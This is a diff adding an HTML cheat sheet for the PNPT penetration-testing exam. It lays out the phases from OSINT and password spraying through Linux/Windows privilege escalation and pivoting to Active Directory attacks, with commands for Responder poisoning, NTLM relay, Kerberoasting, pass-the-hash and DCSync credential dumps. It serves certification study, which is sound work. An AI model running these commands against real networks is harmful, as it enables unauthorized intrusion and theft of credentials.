@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PNPT Exam Methodology — Cheat Sheet</title>
+<style>
+  :root{
+    --bg:#0b1220; --panel:#111c2e; --panel2:#0e1826; --ink:#e6edf5; --muted:#93a4bb;
+    --teal:#14b8a6; --teal-d:#0f766e; --purple:#a78bfa; --amber:#f59e0b; --red:#f87171;
+    --green:#34d399; --blue:#60a5fa; --line:#1e2d44; --code:#0a1120;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif;
+    background:radial-gradient(1200px 600px at 70% -10%,#14233b 0%,var(--bg) 55%);color:var(--ink);line-height:1.55;}
+  .wrap{max-width:1080px;margin:0 auto;padding:26px 18px 80px;}
+  .hero{border:1px solid var(--line);border-radius:18px;background:linear-gradient(135deg,#102235,#0c1626);padding:28px 26px;position:relative;overflow:hidden;}
+  .hero:before{content:"";position:absolute;inset:0;background:radial-gradient(500px 180px at 85% 0%,rgba(167,139,250,.18),transparent 70%);pointer-events:none;}
+  .tagpill{display:inline-block;font-size:12px;letter-spacing:.14em;text-transform:uppercase;color:var(--purple);border:1px solid #5b4b9e;border-radius:999px;padding:4px 12px;margin-bottom:12px;}
+  h1{margin:.1em 0;font-size:28px;letter-spacing:-.02em;}
+  .sub{color:var(--muted);font-size:15px;max-width:720px;}
+  .nav{display:flex;flex-wrap:wrap;gap:8px;margin-top:18px;}
+  .nav a{font-size:12px;color:var(--purple);border:1px solid #5b4b9e;border-radius:7px;padding:5px 10px;text-decoration:none;}
+  .nav a:hover{background:#1a143550;}
+  .phase{margin-top:24px;border:1px solid var(--line);border-radius:14px;background:var(--panel2);overflow:hidden;break-inside:avoid;page-break-inside:avoid;}
+  .phase > h2{margin:0;padding:14px 18px;font-size:16px;background:linear-gradient(90deg,#171033,#0e1826);border-bottom:1px solid var(--line);}
+  .phase > h2 .n{display:inline-flex;width:26px;height:26px;border-radius:7px;background:#4a3f86;color:#e9e3ff;align-items:center;justify-content:center;font-weight:800;font-size:13px;margin-right:10px;}
+  .phase > h2 small{color:var(--muted);font-weight:400;font-size:12.5px;}
+  .body{padding:12px 18px 16px;}
+  .goal{color:#cdd8e8;font-size:13.5px;margin:4px 0 10px;}
+  .goal b{color:var(--teal);}
+  .lbl{font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--purple);font-weight:700;margin:12px 0 5px;}
+  pre{background:var(--code);border:1px solid var(--line);border-radius:9px;padding:10px 12px;overflow:auto;margin:0 0 6px;}
+  code{font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12.5px;color:#b9f5ea;}
+  .tools{display:flex;flex-wrap:wrap;gap:6px;margin:4px 0 2px;}
+  .tool{font-size:11.5px;color:#ded6f5;background:#1a1435;border:1px solid #3a3160;border-radius:6px;padding:2px 9px;}
+  .note{margin-top:10px;border-left:3px solid var(--amber);background:#2a200f40;border-radius:0 8px 8px 0;padding:8px 12px;font-size:12.5px;color:#f0e6d2;}
+  .note b{color:var(--amber);}
+  .note.teal{border-left-color:var(--teal);background:#0f2a2740;color:#d7e6e3;}
+  .note.teal b{color:var(--teal);}
+  .rules{margin-top:24px;border:1px solid #3a3160;border-radius:14px;background:linear-gradient(135deg,#191335,#120e26);padding:6px 20px 16px;break-inside:avoid;page-break-inside:avoid;}
+  .rules h3{color:var(--purple);font-size:16px;}
+  .rule{display:flex;gap:10px;padding:8px 0;border-bottom:1px dashed #2e2850;font-size:13.5px;color:#ded6f5;}
+  .rule:last-child{border-bottom:0;}
+  .rule i{flex:none;color:var(--amber);font-style:normal;font-weight:700;}
+  footer{margin-top:30px;text-align:center;color:var(--muted);font-size:12.5px;line-height:1.8;}
+  footer b{color:var(--teal);}
+  a{color:var(--teal);}
+
+  @media print {
+    @page { margin: 12mm; }
+    html, body { background:#fff !important; color:#111 !important; }
+    body { line-height:1.4; font-size:11px; }
+    .wrap { max-width:none; padding:0; }
+    .hero { background:#fff !important; border:1px solid #ccc; padding:10px 12px; }
+    .hero:before { display:none; }
+    .tagpill { color:#534ab7; border-color:#534ab7; }
+    h1 { color:#111; font-size:21px; } .sub { color:#333; } .nav { display:none; }
+    .phase { background:#fff !important; border:1px solid #bbb; margin-top:12px; }
+    .phase > h2 { background:#f0edf7 !important; color:#26215c; border-bottom:1px solid #bbb; font-size:13px; }
+    .phase > h2 .n { background:#4a3f86; color:#fff; } .phase > h2 small { color:#555; }
+    .goal, .goal b { color:#222; } .goal b { color:#0f6e56; }
+    .lbl { color:#534ab7; }
+    pre { background:#f4f6f8 !important; border:1px solid #ccc; } code { color:#0a3d36; }
+    .tool { color:#3c3489; background:#eeedfe; border-color:#cecbf6; }
+    .note { color:#4a3a10; background:#fdf7ea; border-left-color:#b45309; } .note b { color:#b45309; }
+    .note.teal { color:#0a3d36; background:#eafaf0; border-left-color:#0f766e; } .note.teal b { color:#0f766e; }
+    .rules { background:#faf9ff !important; border:1px solid #c3b4e8; } .rules h3 { color:#534ab7; }
+    .rule { color:#2a2250; border-bottom:1px dashed #d8d2ec; } .rule i { color:#b45309; }
+    footer { color:#555; } footer b { color:#0f766e; } a { color:#111; text-decoration:none; }
+  }
+</style>
+</head>
+<body>
+<div class="wrap">
+
+  <div class="hero">
+    <span class="tagpill">PNPT · 5-Day Exam · Methodology Map</span>
+    <h1>PNPT Exam Methodology — Cheat Sheet</h1>
+    <p class="sub">The whole engagement in order: OSINT → external foothold → host privesc → pivot → Active Directory → report. The big-picture map. For deep pivoting commands, use the <b style="color:var(--teal)">Pivot Playbook</b>.</p>
+    <div class="nav">
+      <a href="#p1">1 · OSINT</a><a href="#p2">2 · External</a><a href="#p3">3 · PrivEsc</a><a href="#p4">4 · Pivot</a><a href="#p5">5 · Active Directory</a><a href="#p6">6 · Report</a><a href="#rules">Golden rules</a>
+    </div>
+  </div>
+
+  <div class="phase" id="p1">
+    <h2><span class="n">1</span>OSINT &amp; information gathering <small>&nbsp;build your email + password lists</small></h2>
+    <div class="body">
+      <div class="goal">Goal: <b>find employees, email format, breached passwords, exposed assets</b> — the ammunition for external access.</div>
+      <div class="tools"><span class="tool">theHarvester</span><span class="tool">hunter.io</span><span class="tool">LinkedIn</span><span class="tool">dehashed / breach-parse</span><span class="tool">Google dorking</span><span class="tool">whois / dnsrecon</span><span class="tool">sublist3r</span></div>
+      <pre><code>theHarvester -d company.com -b all
+# google dorks: site:company.com filetype:pdf · intitle:"index of"
+# work out the email format (first.last@, flast@) → build a user list</code></pre>
+      <div class="note"><b>Output you want:</b> a <code>users.txt</code> (emails) and a <code>passwords.txt</code> (season+year, company name, breached combos) for Phase 2 spraying.</div>
+    </div>
+  </div>
+
+  <div class="phase" id="p2">
+    <h2><span class="n">2</span>External access — the foothold <small>&nbsp;get from the internet to one internal box</small></h2>
+    <div class="body">
+      <div class="goal">Goal: <b>one shell inside</b>. Via a known exploit, weak/default creds, or a password spray against an external login.</div>
+      <div class="lbl">Scan + enumerate</div>
+      <pre><code>nmap -p- --min-rate 10000 -oA ext TARGET      # full sweep
+nmap -sV -sC -p &lt;open&gt; TARGET                 # versions
+gobuster dir -u http://TARGET -w &lt;wordlist&gt;    # web content
+nikto -h http://TARGET</code></pre>
+      <div class="lbl">Get in</div>
+      <pre><code>searchsploit &lt;product&gt; &lt;version&gt;    # known exploit (READ it first)
+# password spray (mind the lockout policy — slow, one password at a time):
+#   target VPN / OWA / webmail / portals with OSINT users + common pw</code></pre>
+      <div class="tools"><span class="tool">nmap</span><span class="tool">gobuster / ffuf</span><span class="tool">nikto</span><span class="tool">searchsploit</span><span class="tool">msfconsole</span><span class="tool">hydra</span></div>
+      <div class="note"><b>Lockout:</b> spray <i>one</i> password across all users, then wait — never many passwords at one user. Blowing the lockout policy is a classic exam fail.</div>
+    </div>
+  </div>
+
+  <div class="phase" id="p3">
+    <h2><span class="n">3</span>Host privilege escalation <small>&nbsp;standard user → root / SYSTEM</small></h2>
+    <div class="body">
+      <div class="goal">Principle: <b>something runs as root/SYSTEM + you influence what it runs or holds = you inherit its power.</b></div>
+      <div class="lbl">Linux</div>
+      <pre><code>./linpeas.sh            # enumerate everything
+sudo -l                 # sudo rights
+find / -perm -4000 2>/dev/null   # SUID binaries
+# vectors: /etc/passwd, cron, SUID, wildcard injection, writable configs, caps</code></pre>
+      <div class="lbl">Windows</div>
+      <pre><code>.\winPEASany.exe
+whoami /priv            # SeImpersonate? → Potato (GodPotato/PrintSpoofer)
+# vectors: unquoted service paths, weak service perms, AlwaysInstallElevated,
+#          AutoLogon creds (reg query), saved creds (cmdkey + runas /savecred)</code></pre>
+      <div class="tools"><span class="tool">linpeas / winpeas</span><span class="tool">GodPotato</span><span class="tool">PrintSpoofer</span><span class="tool">GTFOBins</span><span class="tool">LOLBAS</span></div>
+      <div class="note teal"><b>Doors vs badges (Windows):</b> doors = perm/ACL misconfigs (services, files, registry) · badges = token privileges (SeImpersonate). Third path = stored/leaked credentials.</div>
+    </div>
+  </div>
+
+  <div class="phase" id="p4">
+    <h2><span class="n">4</span>Internal network &amp; pivoting <small>&nbsp;reach the hidden machines</small></h2>
+    <div class="body">
+      <div class="goal">Goal: from your first box, <b>tunnel into the internal network</b> and enumerate it (this is where AD lives).</div>
+      <pre><code># chisel SOCKS (no SSH):  server on Kali --reverse · client on pivot R:socks
+# proxychains for tools · FoxyProxy (SOCKS5 127.0.0.1:1080) for the browser
+# enumerate internal web apps: identify → default creds → searchsploit → exploit
+proxychains nmap -sT -Pn -p 80,445,3389,5985 INTERNAL_IP</code></pre>
+      <div class="tools"><span class="tool">chisel</span><span class="tool">sshuttle</span><span class="tool">plink / socat</span><span class="tool">proxychains</span><span class="tool">FoxyProxy</span></div>
+      <div class="note teal"><b>Full detail:</b> see your <b>Pivot Playbook</b> cheat sheet — orient → scan → foothold → transfer → pivot → enumerate → browser.</div>
+    </div>
+  </div>
+
+  <div class="phase" id="p5">
+    <h2><span class="n">5</span>Active Directory — the heart of PNPT <small>&nbsp;one domain user → Domain Admin</small></h2>
+    <div class="body">
+      <div class="goal">Goal: enumerate the domain, get a first set of creds, escalate across the domain to <b>Domain Admin</b>, then dump it.</div>
+      <div class="lbl">A · No credentials yet</div>
+      <pre><code>responder -I eth0 -dwv          # poison LLMNR/NBT-NS → capture NTLMv2
+hashcat -m 5600 hash rockyou.txt   # crack the NetNTLMv2
+# or relay instead of crack:  ntlmrelayx.py -tf targets.txt -smb2support</code></pre>
+      <div class="lbl">B · Enumerate (with any creds)</div>
+      <pre><code>enum4linux-ng -A DC_IP
+crackmapexec smb SUBNET -u user -p pass            # spray / validate / shares
+bloodhound-python -d domain -u user -p pass -c all # map attack paths</code></pre>
+      <div class="lbl">C · Credentialed attacks</div>
+      <pre><code>GetUserSPNs.py domain/user:pass -request    # Kerberoast → hashcat -m 13100
+GetNPUsers.py domain/ -usersfile users.txt  # AS-REP roast → hashcat -m 18200
+crackmapexec smb SUBNET -u user -H NTHASH   # Pass-the-Hash
+secretsdump.py domain/user:pass@TARGET      # dump local/sam secrets</code></pre>
+      <div class="lbl">D · To Domain Admin → dump the domain</div>
+      <pre><code># path via BloodHound · GPP cpassword · token impersonation, then:
+secretsdump.py -just-dc domain/DAuser:pass@DC_IP   # DCSync → all NT hashes
+# → Pass-the-Hash the Administrator hash anywhere. Game over.</code></pre>
+      <div class="tools"><span class="tool">Responder</span><span class="tool">ntlmrelayx</span><span class="tool">crackmapexec</span><span class="tool">BloodHound</span><span class="tool">impacket (secretsdump/GetUserSPNs/GetNPUsers/psexec)</span><span class="tool">evil-winrm</span><span class="tool">hashcat</span></div>
+      <div class="note"><b>PNPT is AD-heavy.</b> The usual chain: Responder → crack a hash → BloodHound → Kerberoast / lateral move → DA → DCSync. Drill this chain until it's cold.</div>
+    </div>
+  </div>
+
+  <div class="phase" id="p6">
+    <h2><span class="n">6</span>Reporting &amp; debrief <small>&nbsp;the part that actually passes you</small></h2>
+    <div class="body">
+      <div class="goal">PNPT requires a <b>professional report + a live debrief call</b>. The hacking gets you the data; the report gets you the cert.</div>
+      <pre><code># as you work: screenshot EVERY step (command + result), note every cred,
+#   host, port, finding. You can't re-screenshot after the lab closes.</code></pre>
+      <div class="note"><b>Report must have:</b> executive summary (non-technical), findings with severity + evidence + remediation, the full attack narrative, and an appendix. Then a recorded debrief as if to a real client.</div>
+    </div>
+  </div>
+
+  <div class="rules" id="rules">
+    <h3>⚡ Golden rules for the 5-day exam</h3>
+    <div class="rule"><i>1</i><div>Enumerate relentlessly, document everything. Most "stuck" moments = something you didn't enumerate.</div></div>
+    <div class="rule"><i>2</i><div>Metasploit auto-exploitation is allowed on <b>only ONE</b> machine — spend it wisely; do easy footholds manually.</div></div>
+    <div class="rule"><i>3</i><div>Screenshot as you go (command + output). No evidence = no finding in the report.</div></div>
+    <div class="rule"><i>4</i><div>Password reuse is everywhere — try every cred against every host and service.</div></div>
+    <div class="rule"><i>5</i><div>LHOST = your tunnel interface (tun0), never the internet-facing one. Verify after every restart.</div></div>
+    <div class="rule"><i>6</i><div>"Everything filtered" on every host = check your own connection (VPN/tun0), not their firewall.</div></div>
+    <div class="rule"><i>7</i><div>Pace yourself — 5 days to own the network, then write the report. Sleep is a tool.</div></div>
+  </div>
+
+  <footer>
+    <div><b>PNPT Exam Methodology</b> · the full engagement map · part of the PNPT-Prep study series</div>
+    <div>Built by <b>Red</b> for hands-on PNPT study · built with AI assistance</div>
+    <div>Licensed under <b>CC BY-NC 4.0</b> — free to use &amp; share with credit, not for sale · <b>No real exam content (NDA)</b> · Generic methodology only</div>
+  </footer>
+
+</div>
+</body>
+</html>
